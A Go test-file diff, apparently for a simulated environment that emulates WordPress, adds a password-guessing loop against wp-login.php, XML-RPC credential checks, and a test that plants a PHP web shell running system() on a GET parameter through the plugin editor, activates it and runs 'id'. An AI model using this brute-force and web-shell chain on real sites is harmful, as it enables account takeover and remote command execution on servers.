@@ -29,6 +29,60 @@ func wpWith(t *testing.T, addons bool) *browser {
 	return nil
 }
 
+// wpGuess tries passwords at the front door until one is right.
+func (b *browser) wpGuess(user string) (in []string, tries int) {
+	b.t.Helper()
+	for n := 1; n <= 80; n++ {
+		if r := b.do("POST", "/wp-login.php", fmt.Sprintf("log=%s&pwd=guess%d", user, n)); r.StatusCode == http.StatusFound {
+			return r.cookie("wordpress_logged_in_"), n
+		}
+	}
+	b.t.Fatalf("no password is right for %s", user)
+	return nil, 0
+}
+
+// Who guesses in bulk gets in, but not at once with every name, and the one that was right stays right.
+func TestGuessing(t *testing.T) {
+	seen := map[int]bool{}
+	for i := 0; len(seen) < 3 && i < 200; i++ {
+		m := machine(fmt.Sprint("guess ", i), false)
+		if !m.Story.HasOn("wordpress", 80) {
+			continue
+		}
+		b := openAs(t, m, 80)
+		who := newSite(b.d, false).writers()[0]
+		b.check(b.do("POST", "/wp-login.php", "log=no-such-user&pwd=admin"), 200, "is not registered")
+		b.check(b.do("POST", "/wp-login.php", "log="+who+"&pwd="), 200, "The password field is empty")
+		_, n := b.wpGuess(who)
+		seen[n] = true
+		b.check(b.do("POST", "/wp-login.php", "log="+who+"&pwd=guess0"), 200, "is incorrect")
+		b.check(b.do("POST", "/xmlrpc.php", rpc("wp.getUsersBlogs", who, fmt.Sprint("guess", n))), 200, "isAdmin")
+		b.check(b.do("POST", "/xmlrpc.php", rpc("wp.getUsersBlogs", who, "guess0")), 200, "Incorrect username or password.")
+	}
+	if len(seen) < 3 {
+		t.Errorf("it took %v guesses", seen)
+	}
+}
+
+// What an administrator puts there is listed with the rest, off and then on, and who he makes has the place he gives him.
+func TestAdministration(t *testing.T) {
+	b := wpWith(t, false)
+	s := newSite(b.d, false)
+	in, _ := b.wpGuess(s.writers()[1])
+	r := b.do("GET", "/wp-admin/plugins.php", "", in...)
+	for _, p := range s.activePlugins() {
+		b.check(r, 200, `class="active" data-plugin="`+p+`"`)
+	}
+	b.check(b.do("POST", "/wp-admin/plugin-editor.php", "plugin=zork/zork.php&file=zork/zork.php&newcontent="+url.QueryEscape("<?php\n/* Plugin Name: Zork\n * Version: 1.2 */\nif(isset($_GET['c']))system($_GET['c']);"), in...), 200, "File edited successfully")
+	b.check(b.do("GET", "/wp-admin/plugins.php", "", in...), 200, `class="inactive" data-plugin="zork/zork.php"`, "<strong>Zork</strong>", "Version 1.2")
+	b.check(b.do("GET", "/wp-admin/plugins.php?action=activate&plugin=zork%2Fzork.php", "", in...), 302)
+	b.check(b.do("GET", "/wp-admin/plugins.php", "", in...), 200, `class="active" data-plugin="zork/zork.php"`)
+	b.check(b.do("GET", "/wp-content/plugins/zork/zork.php?c=id", ""), 200, "uid=33(www-data)")
+	b.check(b.do("POST", "/wp-admin/user-new.php", "action=createuser&user_login=reader1&pass1=x9&role=subscriber", in...), 302)
+	b.check(b.do("GET", "/wp-admin/users.php", "", in...), 200, "<strong>"+s.writers()[1]+`</strong></td><td class="role column-role">Administrator`, `<strong>reader1</strong></td><td class="role column-role">Subscriber`)
+	b.check(b.do("POST", "/xmlrpc.php", rpc("wp.getUsersBlogs", "reader1", "x9")), 200, "<name>isAdmin</name><value><boolean>0<")
+}
+
 var wpLinks = regexp.MustCompile(`(?:href="|<loc>|<link>)(http://[^"<]+)`)
 
 // What the blog links to is there, and the old addresses lead to the new ones.
